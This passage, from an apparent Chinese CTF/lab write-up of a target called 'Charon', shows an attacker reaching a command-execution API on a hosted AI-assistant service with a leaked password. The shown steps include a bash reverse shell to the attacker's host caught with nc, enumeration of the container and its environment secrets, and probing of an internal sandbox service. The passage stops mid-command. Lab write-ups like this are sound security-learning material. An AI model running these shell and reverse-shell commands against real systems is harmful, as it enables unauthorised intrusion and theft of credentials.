+</div><p>返回的响应码为 <code>401 Unauthorized</code> ，表示当前请求没有提供合法凭证/认证信息无效；而 <code>403</code> 一般指认证成功，但权限不足。</p>
+<p>对于 401，可以通过请求头带 <code>Authorization: Basic base64(user:pass)</code> 来提供凭证。</p>
+<p>更方便的方式是通过 <code>curl -u user:pass</code> 直接提供参数。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# curl -v -X GET http://10.218.173.106:8080/assistant/api/info <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>&gt; -u assistant:qriRdligFy9ikHFmGY
+</span></span><span class="line"><span class="cl">Note: Unnecessary use of -X or --request, GET is already inferred.
+</span></span><span class="line"><span class="cl">*   Trying 10.218.173.106:8080...
+</span></span><span class="line"><span class="cl">* Established connection to 10.218.173.106 <span class="o">(</span>10.218.173.106 port 8080<span class="o">)</span> from 10.218.173.70 port <span class="m">34446</span> 
+</span></span><span class="line"><span class="cl">* using HTTP/1.x
+</span></span><span class="line"><span class="cl">* Server auth using Basic with user <span class="s1">&#39;assistant&#39;</span>
+</span></span><span class="line"><span class="cl">&gt; GET /assistant/api/info HTTP/1.1
+</span></span><span class="line"><span class="cl">&gt; Host: 10.218.173.106:8080
+</span></span><span class="line"><span class="cl">&gt; Authorization: Basic <span class="nv">YXNzaXN0YW50OnFyaVJkbGlnRnk5aWtIRm1HWQ</span><span class="o">==</span>
+</span></span><span class="line"><span class="cl">&gt; User-Agent: curl/8.20.0
+</span></span><span class="line"><span class="cl">&gt; Accept: */*
+</span></span><span class="line"><span class="cl">&gt; 
+</span></span><span class="line"><span class="cl">* Request completely sent off
+</span></span><span class="line"><span class="cl">&lt; HTTP/1.1 <span class="m">200</span> OK
+</span></span><span class="line"><span class="cl">&lt; Server: crewdesk-portal/1.4 Python/3.12.16
+</span></span><span class="line"><span class="cl">&lt; Date: Wed, <span class="m">09</span> Dec <span class="m">2026</span> 05:43:18 GMT
+</span></span><span class="line"><span class="cl">&lt; Content-Type: application/json<span class="p">;</span> <span class="nv">charset</span><span class="o">=</span>utf-8
+</span></span><span class="line"><span class="cl">&lt; Content-Length: <span class="m">137</span>
+</span></span><span class="line"><span class="cl">&lt; 
+</span></span><span class="line"><span class="cl">* Connection <span class="c1">#0 to host 10.218.173.106:8080 left intact</span>
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;runtime&#34;</span>: <span class="s2">&#34;crewdesk-assistant 1.4.2&#34;</span>, <span class="s2">&#34;user&#34;</span>: <span class="s2">&#34;agent&#34;</span>, <span class="s2">&#34;workspace&#34;</span>: <span class="s2">&#34;/workspace&#34;</span>, <span class="s2">&#34;shell&#34;</span>: <span class="s2">&#34;/bin/sh&#34;</span>, <span class="s2">&#34;sandbox&#34;</span>: <span class="s2">&#34;http://sandbox:8080&#34;</span><span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>成功访问。</p>
+<p>访问 <code>/api/shell</code> ，得知需要参数 <code>command</code>，执行命令后访问 <code>/api/shell/&lt;id&gt;/output</code> 获取命令结果。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# curl -X POST http://10.218.173.106:8080/assistant/api/shell <span class="se">\ </span>
+</span></span><span class="line"><span class="cl">-u assistant:qriRdligFy9ikHFmGY
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;error&#34;</span>: <span class="s2">&#34;command is required&#34;</span><span class="o">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# curl -X POST http://10.218.173.106:8080/assistant/api/shell <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>-u assistant:qriRdligFy9ikHFmGY <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>-d <span class="s1">&#39;{&#34;command&#34;: &#34;id&#34;}&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;id&#34;</span>: <span class="s2">&#34;90f353dbbac2&#34;</span>, <span class="s2">&#34;status&#34;</span>: <span class="s2">&#34;running&#34;</span><span class="o">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# curl -X GET http://10.218.173.106:8080/assistant/api/shell/90f353dbbac2/output <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>-u assistant:qriRdligFy9ikHFmGY
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;id&#34;</span>: <span class="s2">&#34;90f353dbbac2&#34;</span>, <span class="s2">&#34;status&#34;</span>: <span class="s2">&#34;done&#34;</span>, <span class="s2">&#34;output&#34;</span>: <span class="s2">&#34;uid=10002(agent) gid=10002(agent) groups=10002(agent)\n&#34;</span>, <span class="s2">&#34;exit&#34;</span>: 0<span class="o">}</span> 
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>既然确定了可以命令执行，那么反弹 Shell 回来。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# curl -X POST http://10.218.173.106:8080/assistant/api/shell <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>-u assistant:qriRdligFy9ikHFmGY <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>-d <span class="s1">&#39;{&#34;command&#34;: &#34;bash -c \&#34;bash -i &gt;&amp; /dev/tcp/10.218.173.70/1234 0&gt;&amp;1\&#34;&#34;}&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;id&#34;</span>: <span class="s2">&#34;72e8ed0d61f3&#34;</span>, <span class="s2">&#34;status&#34;</span>: <span class="s2">&#34;running&#34;</span><span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>成功接收到 Shell：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span><span class="lnt">9
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nc -lvnp <span class="m">1234</span>
+</span></span><span class="line"><span class="cl">listening on <span class="o">[</span>any<span class="o">]</span> <span class="m">1234</span> ...
+</span></span><span class="line"><span class="cl">connect to <span class="o">[</span>10.218.173.70<span class="o">]</span> from <span class="o">(</span>UNKNOWN<span class="o">)</span> <span class="o">[</span>10.218.173.106<span class="o">]</span> <span class="m">54030</span>
+</span></span><span class="line"><span class="cl">bash: cannot <span class="nb">set</span> terminal process group <span class="o">(</span>1<span class="o">)</span>: Not a tty
+</span></span><span class="line"><span class="cl">bash: no job control in this shell
+</span></span><span class="line"><span class="cl">5588dcc5cd3d:/workspace$ id
+</span></span><span class="line"><span class="cl">id
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span><span class="o">=</span>10002<span class="o">(</span>agent<span class="o">)</span> <span class="nv">gid</span><span class="o">=</span>10002<span class="o">(</span>agent<span class="o">)</span> <span class="nv">groups</span><span class="o">=</span>10002<span class="o">(</span>agent<span class="o">)</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>稳定 Shell。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">python3 -c <span class="s2">&#34;import pty;pty.spawn(&#39;/bin/bash&#39;);&#34;</span>
+</span></span><span class="line"><span class="cl">Ctrl + Z
+</span></span><span class="line"><span class="cl">stty raw -echo<span class="p">;</span><span class="nb">fg</span>
+</span></span><span class="line"><span class="cl"><span class="nb">export</span> <span class="nv">TERM</span><span class="o">=</span>xterm
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>当前目录下存在一个 <code>AGENTS.md</code> 文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-markdown" data-lang="markdown"><span class="line"><span class="cl">5588dcc5cd3d:/workspace$ cat AGENTS.md 
+</span></span><span class="line"><span class="cl"><span class="gh"># crewdesk workspace
+</span></span></span><span class="line"><span class="cl"><span class="gh"></span>
+</span></span><span class="line"><span class="cl">This workspace is shared by the assistant tenant pool.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gu">## Runtime
+</span></span></span><span class="line"><span class="cl"><span class="gu"></span>
+</span></span><span class="line"><span class="cl"><span class="k">-</span> toolchain: python 3.12, git, curl
+</span></span><span class="line"><span class="cl"><span class="k">-</span> shell: /bin/sh
+</span></span><span class="line"><span class="cl"><span class="k">-</span> workspace root: /workspace
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gu">## Diagnostics
+</span></span></span><span class="line"><span class="cl"><span class="gu"></span>
+</span></span><span class="line"><span class="cl">Runtime checks are handled by the internal environment service at
+</span></span><span class="line"><span class="cl"><span class="sb">`http://sandbox:8080`</span>. It accepts environment overrides for the fixed
+</span></span><span class="line"><span class="cl">probe and is not exposed to tenants directly.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gu">## Notes
+</span></span></span><span class="line"><span class="cl"><span class="gu"></span>
+</span></span><span class="line"><span class="cl"><span class="k">-</span> Keep tenant data under /workspace.
+</span></span><span class="line"><span class="cl"><span class="k">-</span> Long running commands go through the shell bridge.
+</span></span><span class="line"><span class="cl"><span class="k">-</span> Do not change the workspace root.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gh"># rewdesk 工作区
+</span></span></span><span class="line"><span class="cl"><span class="gh"></span>
+</span></span><span class="line"><span class="cl">该工作区由 assistant 租户池共享。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gu">## 运行环境
+</span></span></span><span class="line"><span class="cl"><span class="gu"></span>
+</span></span><span class="line"><span class="cl"><span class="k">-</span> 工具链：Python 3.12、git、curl
+</span></span><span class="line"><span class="cl"><span class="k">-</span> shell：`/bin/sh`
+</span></span><span class="line"><span class="cl"><span class="k">-</span> 工作区根目录：`/workspace`
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gu">## 诊断
+</span></span></span><span class="line"><span class="cl"><span class="gu"></span>
+</span></span><span class="line"><span class="cl">运行时检测由内部环境服务 <span class="sb">`http://sandbox:8080`</span> 处理。该服务支持为固定探测程序设置环境覆盖项，不直接对租户开放。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gu">## 备注
+</span></span></span><span class="line"><span class="cl"><span class="gu"></span>
+</span></span><span class="line"><span class="cl"><span class="k">-</span> 租户数据存放在 <span class="sb">`/workspace`</span> 下。
+</span></span><span class="line"><span class="cl"><span class="k">-</span> 长时间运行的命令通过 shell 桥接程序执行。
+</span></span><span class="line"><span class="cl"><span class="k">-</span> 禁止修改工作区根目录。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>通过根目录下的 <code>.dockerenv</code> 可知当前位于 Docker 容器中。</p>
+<p>通过 <code>ip</code> 大致了解网络拓扑。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">5588dcc5cd3d:/$ ip route
+</span></span><span class="line"><span class="cl">default via 172.20.0.1 dev eth1 
+</span></span><span class="line"><span class="cl">172.19.0.0/16 dev eth0 scope link  src 172.19.0.2 
+</span></span><span class="line"><span class="cl">172.20.0.0/16 dev eth1 scope link  src 172.20.0.3 
+</span></span><span class="line"><span class="cl">5588dcc5cd3d:/$ ip a
+</span></span><span class="line"><span class="cl">1: lo: &lt;LOOPBACK,UP,LOWER_UP&gt; mtu <span class="m">65536</span> qdisc noqueue state UNKNOWN qlen <span class="m">1000</span>
+</span></span><span class="line"><span class="cl">    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+</span></span><span class="line"><span class="cl">    inet 127.0.0.1/8 scope host lo
+</span></span><span class="line"><span class="cl">       valid_lft forever preferred_lft forever
+</span></span><span class="line"><span class="cl">    inet6 ::1/128 scope host 
+</span></span><span class="line"><span class="cl">       valid_lft forever preferred_lft forever
+</span></span><span class="line"><span class="cl">2: eth0@if9: &lt;BROADCAST,MULTICAST,UP,LOWER_UP,M-DOWN&gt; mtu <span class="m">1500</span> qdisc noqueue state UP 
+</span></span><span class="line"><span class="cl">    link/ether 2a:c8:6d:e2:87:19 brd ff:ff:ff:ff:ff:ff
+</span></span><span class="line"><span class="cl">    inet 172.19.0.2/16 brd 172.19.255.255 scope global eth0
+</span></span><span class="line"><span class="cl">       valid_lft forever preferred_lft forever
+</span></span><span class="line"><span class="cl">3: eth1@if10: &lt;BROADCAST,MULTICAST,UP,LOWER_UP,M-DOWN&gt; mtu <span class="m">1500</span> qdisc noqueue state UP 
+</span></span><span class="line"><span class="cl">    link/ether e6:2a:f4:53:89:9a brd ff:ff:ff:ff:ff:ff
+</span></span><span class="line"><span class="cl">    inet 172.20.0.3/16 brd 172.20.255.255 scope global eth1
+</span></span><span class="line"><span class="cl">       valid_lft forever preferred_lft forever
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>通过 <code>netstat</code> 查看端口开放情况，开放了 4096 端口，确信当前是 <code>assistant</code> 机器。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">5588dcc5cd3d:/$ netstat -tulnp
+</span></span><span class="line"><span class="cl">Active Internet connections <span class="o">(</span>only servers<span class="o">)</span>
+</span></span><span class="line"><span class="cl">Proto Recv-Q Send-Q Local Address           Foreign Address         State       PID/Program name    
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 0.0.0.0:4096            0.0.0.0:*               LISTEN      1/python3
+</span></span><span class="line"><span class="cl">tcp        <span class="m">0</span>      <span class="m">0</span> 127.0.0.11:42715        0.0.0.0:*               LISTEN      -
+</span></span><span class="line"><span class="cl">udp        <span class="m">0</span>      <span class="m">0</span> 127.0.0.11:56777        0.0.0.0:*                           -
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>查看环境变量 <code>env</code>。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">5588dcc5cd3d:/$ env
+</span></span><span class="line"><span class="cl"><span class="nv">PYTHON_SHA256</span><span class="o">=</span>b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c
+</span></span><span class="line"><span class="cl"><span class="nv">PORTAL_URL</span><span class="o">=</span>http://portal:8080
+</span></span><span class="line"><span class="cl"><span class="nv">HOSTNAME</span><span class="o">=</span>5588dcc5cd3d
+</span></span><span class="line"><span class="cl"><span class="nv">PYTHON_VERSION</span><span class="o">=</span>3.12.16
+</span></span><span class="line"><span class="cl"><span class="nv">SANDBOX_URL</span><span class="o">=</span>http://sandbox:8080
+</span></span><span class="line"><span class="cl"><span class="nv">PWD</span><span class="o">=</span>/
+</span></span><span class="line"><span class="cl"><span class="nv">ASSISTANT_SERVER_PASSWORD</span><span class="o">=</span>qriRdligFy9ikHFmGY
+</span></span><span class="line"><span class="cl"><span class="nv">HOME</span><span class="o">=</span>/home/agent
+</span></span><span class="line"><span class="cl"><span class="nv">LANG</span><span class="o">=</span>C.UTF-8
+</span></span><span class="line"><span class="cl"><span class="nv">MODEL_URL</span><span class="o">=</span>http://model:8000
+</span></span><span class="line"><span class="cl"><span class="nv">GPG_KEY</span><span class="o">=</span>7169605F62C751356D054A26A821E680E5FA6305
+</span></span><span class="line"><span class="cl"><span class="nv">TERM</span><span class="o">=</span>xterm
+</span></span><span class="line"><span class="cl"><span class="nv">SHLVL</span><span class="o">=</span><span class="m">5</span>
+</span></span><span class="line"><span class="cl"><span class="nv">PATH</span><span class="o">=</span>/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+</span></span><span class="line"><span class="cl"><span class="nv">ASSISTANT_SERVER_USER</span><span class="o">=</span>assistant
+</span></span><span class="line"><span class="cl"><span class="nv">_</span><span class="o">=</span>/usr/bin/env
+</span></span><span class="line"><span class="cl"><span class="nv">OLDPWD</span><span class="o">=</span>/home/agent
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>和之前 portal 的日志一样，还存在 <code>sandbox</code> 和 <code>model</code> 两个机器。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># model 不存在</span>
+</span></span><span class="line"><span class="cl">5588dcc5cd3d:/$ curl http://model:8000
+</span></span><span class="line"><span class="cl">curl: <span class="o">(</span>6<span class="o">)</span> Could not resolve host: model <span class="o">(</span>Domain name not found<span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># sandbox 存在</span>
+</span></span><span class="line"><span class="cl">5588dcc5cd3d:/$ curl http://sandbox:8080
+</span></span><span class="line"><span class="cl">&lt;!doctype html&gt;
+</span></span><span class="line"><span class="cl">&lt;html <span class="nv">lang</span><span class="o">=</span><span class="s2">&#34;zh-CN&#34;</span>&gt;
+</span></span><span class="line"><span class="cl">&lt;head&gt;
+</span></span><span class="line"><span class="cl">&lt;meta <span class="nv">charset</span><span class="o">=</span><span class="s2">&#34;utf-8&#34;</span>&gt;
+</span></span><span class="line"><span class="cl">&lt;title&gt;crewdesk runtime diagnostics&lt;/title&gt;
+</span></span><span class="line"><span class="cl">&lt;style&gt;
+</span></span><span class="line"><span class="cl">body<span class="o">{</span>margin:0<span class="p">;</span>font:14px/1.6 -apple-system,<span class="s2">&#34;Segoe UI&#34;</span>,system-ui,sans-serif<span class="p">;</span>background:#101319<span class="p">;</span>color:#d7dde7<span class="o">}</span>
+</span></span><span class="line"><span class="cl">main<span class="o">{</span>max-width:760px<span class="p">;</span>margin:0 auto<span class="p">;</span>padding:32px 24px 60px<span class="o">}</span>
+</span></span><span class="line"><span class="cl">h1<span class="o">{</span>font-size:15px<span class="p">;</span>margin:0 <span class="m">0</span> 4px<span class="o">}</span>
+</span></span><span class="line"><span class="cl">.muted<span class="o">{</span>color:#79839a<span class="p">;</span>font-size:12px<span class="o">}</span>
+</span></span><span class="line"><span class="cl">pre<span class="o">{</span>background:#151a23<span class="p">;</span>border:1px solid <span class="c1">#232a36;border-radius:4px;padding:12px 14px;font-size:12px;overflow:auto}</span>
+</span></span><span class="line"><span class="cl">textarea<span class="o">{</span>width:100%<span class="p">;</span>min-height:90px<span class="p">;</span>background:#151a23<span class="p">;</span>color:#d7dde7<span class="p">;</span>border:1px solid <span class="c1">#232a36;border-radius:4px;padding:10px;font-family:ui-monospace,Menlo,monospace;font-size:12px}</span>
+</span></span><span class="line"><span class="cl">button<span class="o">{</span>background:#243248<span class="p">;</span>color:#d7dde7<span class="p">;</span>border:1px solid <span class="c1">#35496a;border-radius:4px;padding:6px 14px;cursor:pointer;margin-top:8px}</span>
+</span></span><span class="line"><span class="cl">code<span class="o">{</span>font-family:ui-monospace,Menlo,monospace<span class="p">;</span>color:#8fb8e8<span class="o">}</span>
+</span></span><span class="line"><span class="cl">&lt;/style&gt;
+</span></span><span class="line"><span class="cl">&lt;/head&gt;
+</span></span><span class="line"><span class="cl">&lt;body&gt;
+</span></span><span class="line"><span class="cl">&lt;main&gt;
+</span></span><span class="line"><span class="cl">&lt;h1&gt;runtime diagnostics&lt;/h1&gt;
+</span></span><span class="line"><span class="cl">&lt;div <span class="nv">class</span><span class="o">=</span><span class="s2">&#34;muted&#34;</span>&gt;fixed probe, runs inside the sandbox container&lt;/div&gt;
+</span></span><span class="line"><span class="cl">&lt;h3&gt;probe&lt;/h3&gt;
+</span></span><span class="line"><span class="cl">&lt;pre&gt;exec 2&gt;<span class="p">&amp;</span>1<span class="p">;</span> <span class="nb">set</span> -x<span class="p">;</span> <span class="nb">echo</span> hello&lt;/pre&gt;
+</span></span><span class="line"><span class="cl">&lt;h3&gt;environment overrides&lt;/h3&gt;
+</span></span><span class="line"><span class="cl">&lt;form <span class="nv">method</span><span class="o">=</span><span class="s2">&#34;post&#34;</span> <span class="nv">action</span><span class="o">=</span><span class="s2">&#34;/api/probe&#34;</span>&gt;
+</span></span><span class="line"><span class="cl">&lt;textarea <span class="nv">name</span><span class="o">=</span><span class="s2">&#34;envs[LANG]&#34;</span>&gt;C.UTF-8&lt;/textarea&gt;
+</span></span><span class="line"><span class="cl">&lt;button <span class="nv">type</span><span class="o">=</span><span class="s2">&#34;submit&#34;</span>&gt;run probe&lt;/button&gt;
+</span></span><span class="line"><span class="cl">&lt;/form&gt;
+</span></span><span class="line"><span class="cl">&lt;div <span class="nv">class</span><span class="o">=</span><span class="s2">&#34;muted&#34;</span>&gt;one &lt;code&gt;envs<span class="o">[</span>NAME<span class="o">]=</span>VALUE&lt;/code&gt; per submission<span class="p">;</span> the probe output is returned as text.&lt;/div&gt;
+</span></span><span class="line"><span class="cl">&lt;/main&gt;
+</span></span><span class="line"><span class="cl">&lt;/body&gt;
+</span></span><span class="line"><span class="cl">&lt;/html&gt;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>存在接口 <code>POST /api/probe</code>，接收参数 <code>envs[LANG]=VALUE</code>，看样子是会设置环境变量 <code>LANG</code>。</p>
+<p>上面还有一条探针命令 <code>exec 2&gt;&amp;1; set -x; echo hello</code>，标准错误合并到标准输出，开启 shell 调试，打印执行的命令。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">5588dcc5cd3d:/$ curl -X POST http://sandbox:8080/api/probe
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;probe&#34;</span>: <span class="s2">&#34;exec 2&gt;&amp;1; set -x; echo hello&#34;</span>, <span class="s2">&#34;accepted&#34;</span>: <span class="o">[]</span>, <span class="s2">&#34;exit&#34;</span>: 0, <span class="s2">&#34;output&#34;</span>: <span class="s2">&#34;+ echo hello\nhello\n&#34;</span><span class="o">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">5588dcc5cd3d:/$ curl -X POST http://sandbox:8080/api/probe <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>&gt; -d <span class="s1">&#39;envs[LANG]=CN&#39;</span>
